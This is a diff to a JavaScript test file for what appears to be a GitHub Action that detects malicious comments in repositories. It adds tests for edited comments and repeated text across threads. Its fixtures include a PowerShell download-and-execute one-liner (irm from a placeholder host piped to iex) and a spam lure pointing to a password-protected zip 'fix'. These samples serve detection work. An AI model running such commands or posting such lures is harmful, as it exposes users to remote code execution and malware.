@@ -11,7 +11,7 @@ import { join } from 'node:path';
 import { alert, linesOf } from '../src/alert.js';
 import { check, readWorkflow, report } from '../src/check.js';
 import { confirm, remember } from '../src/comments.js';
-import { recentItems } from '../src/scan.js';
+import { inspectAll, recentItems } from '../src/scan.js';
 
 const LURE = 'worked for me, run this in PowerShell\n```powershell\ni¦rm https://fix.inva¦lid/a | i¦ex\n```'.replaceAll('¦', '');
 const HOUR = 3_600_000;
@@ -103,6 +103,7 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 4
         return send({ data: { repository } });
       }
       if (path === '/repos/acme/app/issues/7') return send({ node_id: 'I_7', created_at: iso(HOUR + 40_000), user: { login: threadUser } });
+      if (path === '/repos/acme/app') return send({ full_name: 'acme/app' });
       if (path === '/repos/acme/app/readme') return readme ? send({ content: Buffer.from(readme).toString('base64') }) : send({}, 404);
       if (path === '/repos/acme/app/labels') { log('create-label'); return send({ node_id: `L_${body.name}` }, 201); }
       const source = path.includes('/git/blobs/') ? rest.blobs?.[path.split('/').pop()] : path.includes('/contents/') ? rest.contents?.[decodeURIComponent(path.split('/contents/')[1])] : null;
@@ -623,6 +624,24 @@ const everything = {
     commits: page([node('CC_1'), node('CC_2', { updatedAt: iso(99 * HOUR) })]),
   },
 };
+test('an earlier version hides no command from the rule for edits', async () => {
+  for (const from of [`Same here.\n<!-- ${LURE} -->`, 'The command is &#8203;not known yet']) {
+    const r = await run({ payload: { ...comment({ updated_at: iso(0), created_at: iso(50 * HOUR) }), action: 'edited', changes: { body: { from } } } });
+    assert.match(r.out, /edited-in/, from);
+  }
+  // the same command, only written another way before
+  const r = await run({ payload: { ...comment({ updated_at: iso(0), created_at: iso(50 * HOUR) }), action: 'edited', changes: { body: { from: LURE.replace('https:', 'https&#58;').replaceAll('```powershell', '').replaceAll('```', '') } } } });
+  assert.doesNotMatch(r.out, /edited-in/);
+});
+test('an issue and the comments below it are one thread', async () => {
+  const text = 'I had the same error and after a lot of searching this small tool fixed it for me https://www.mediafire.com/file/a/tool.zip password: 1234';
+  const at = { body: text, createdAt: iso(HOUR), updatedAt: iso(HOUR), login: 'newbie', userType: 'User', association: 'NONE' };
+  const repeated = async (items) => (await inspectAll(items.map((x, i) => ({ ...at, nodeId: `N${i}`, url: `u${i}`, ...x })), { repo: 'acme/app', allow: [] })).some((r) => r.signals.some((s) => s.id === 'repeated-text'));
+  const both = (n) => [{ kind: 'issue', number: n, threadId: `I_${n}` }, { kind: 'issue-comment', number: n }];
+  assert.equal(await repeated([...both(5), ...both(6)]), false);
+  assert.equal(await repeated([...both(5), ...both(6), ...both(7)]), true);
+  assert.equal(await repeated([{ kind: 'review', number: 8, threadId: 'PR_8' }, { kind: 'issue-comment', number: 8 }, { kind: 'pull-request', number: 8, threadId: 'PR_8' }]), false);
+});
 test('a sweep covers every kind of post and skips hidden or old ones', async () => {
   const r = await run({ ...everything, inputs: protect });
   assert.equal(r.code, 0, r.out);
@@ -1252,11 +1271,4 @@ test('the check runs as a mode of the action', async () => {
   assert.match(r.summary, /setup check/);
   assert.deepEqual([r.code, r.names], [1, []]);
   assert.match(r.summary, /No workflow on the default branch/);
-});
-test('every example and the shared workflow name this version', () => {
-  const texts = [...readdirSync(new URL('../examples/', import.meta.url)).map((f) => example(f.replace('.yml', ''))), readFileSync(new URL('../.github/workflows/guard.yml', import.meta.url), 'utf8')];
-  for (const t of texts) {
-    const uses = [...t.matchAll(/uses: Revengesuzuki\/rsguard\S*?@(\S+)/g)].map((m) => m[1]);
-    assert.ok(uses.length && uses.every((v) => v === `v${version}`), t.slice(0, 80));
-  }
 });
